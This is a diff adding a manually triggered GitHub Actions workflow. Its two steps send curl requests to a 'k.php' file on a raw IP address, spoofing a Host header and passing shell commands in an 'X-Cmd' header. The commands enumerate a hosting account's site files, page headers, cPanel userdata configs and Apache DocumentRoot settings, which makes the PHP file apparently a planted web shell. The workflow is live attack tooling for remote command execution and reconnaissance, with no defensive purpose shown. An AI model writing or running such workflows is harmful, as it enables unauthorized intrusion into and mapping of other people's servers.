@@ -1,0 +1,12 @@
+name: i25278-kphp-tree
+on:
+  workflow_dispatch:
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: tree
+        run: |
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==TESTTREE==; find /home/maninorg/test.maninorg.com -maxdepth 3 -type f 2>/dev/null | head -150; echo ==TESTROOT==; ls -la /home/maninorg/test.maninorg.com; echo ==TESTPUBLICHEAD==; grep -RniE '<head>|</head>|<title' /home/maninorg/test.maninorg.com --include=*.php --include=*.html 2>/dev/null | head -40; echo ==END==" "https://167.235.12.115/k.php"; echo
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==CONF==; for v in test.maninorg.com maninorg.com codelulu.maninorg.com; do echo ---\$v---; cat /var/cpanel/userdata/maninorg/\$v 2>&1; cat /var/cpanel/userdata/maninorg/\${v}_SSL 2>&1; done; echo ==APACHECONF==; find /etc/apache2/conf.d -type f 2>/dev/null | head -40; grep -Rh 'DocumentRoot' /etc/apache2/conf.d 2>/dev/null | head -40; echo ==END==" "https://167.235.12.115/k.php"; echo
